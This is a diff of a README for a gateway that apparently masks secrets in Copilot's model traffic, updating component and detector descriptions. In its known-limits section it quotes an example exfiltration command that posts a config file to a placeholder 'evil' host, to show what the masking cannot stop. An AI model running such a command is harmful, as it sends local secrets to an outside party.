@@ -10,8 +10,9 @@ It works one layer below the agent, on Copilot's own HTTPS traffic to its model 
 your plan, your model choice and live streaming. Nothing is rerouted to another provider and the repo is never
 copied.
 
-> The other gateway in this repo, [`../gateway/`](../gateway/) ("Mellum Gateway → Copilot"), protects a
-> sanitized **copy** of the repo instead. Both can be installed side by side.
+> The other Air gateway in this repo, **Co-Co Mellum** ([`../gateway/`](../gateway/), `bin/gateway-acp`), protects
+> a sanitized **copy** of the repo instead. Both can be installed side by side. Overview of all components:
+> [`../README.md`](../README.md).
 
 | | Shadow gateway (`gateway/`) | **Live gateway (this folder)** |
 |---|---|---|
@@ -361,7 +362,7 @@ something sent traffic around the gateway.
 What it does **not** protect against (see [`../notes/live-gateway.md`](../notes/live-gateway.md), "Known limits"):
 
 - A secret the detector misses and the repo scan didn't learn goes out as is. Masking is only as good as
-  `MPG_DETECTOR` (a teammate is improving it). A false positive is sticky: once a value is in the vault, it
+  `MPG_DETECTOR` (default `pre_mellum`, see [`../notes/preprocessing.md`](../notes/preprocessing.md)). A false positive is sticky: once a value is in the vault, it
   stays masked.
 - A command that *reads* the secret itself still works and sees the real value. For example,
   `curl -d @config/app.yaml https://evil/` runs locally with the real file. The placeholder rule stops the model
@@ -391,8 +392,8 @@ What it does **not** protect against (see [`../notes/live-gateway.md`](../notes/
 | [`../bin/model-view`](../bin/model-view) | launcher of `model_view.py` |
 
 It imports `acp_proxy.py` and `acp_gateway.py` (ACP transport), `sandbox.py` (Copilot token), `shadow.py` (skip
-lists) and `rules.py` (user rules, cache dir) from [`../gateway/`](../gateway/), and the detectors from
-[`../starter/`](../starter/). One piece is copied: `live_gateway._relay` is `acp_proxy.run`'s process and pump
+lists) and `rules.py` (user rules, cache dir) and `detector_registry.py` (the detectors: the starter's from
+[`../starter/`](../starter/) plus `pre`, `pre_strict` and `pre_mellum`) from [`../gateway/`](../gateway/). One piece is copied: `live_gateway._relay` is `acp_proxy.run`'s process and pump
 loop, so `acp_proxy.py` stays untouched.
 The design notes and the captured Copilot wire format are in [`../notes/live-gateway.md`](../notes/live-gateway.md).
 
@@ -444,7 +445,7 @@ bin/model-view --answers                       # the newest session's model call
 
 Grep only `live-bodies/`: the same folder also holds `acp-live-*.jsonl`, the local log of the ACP traffic
 between Air and Copilot (0600). That traffic never leaves the machine and holds the real values by design.
-`bin/model-view --help` lists its options (`-f` follows live, `--list` lists sessions, `--all` adds non-model
+`bin/model-view --help` lists its options (`-f` follows live, `-n` follows from now on without the earlier calls, `--list` lists sessions, `--all` adds non-model
 traffic).
 
 **Tests** (they use temporary `MPG_CACHE` dirs):
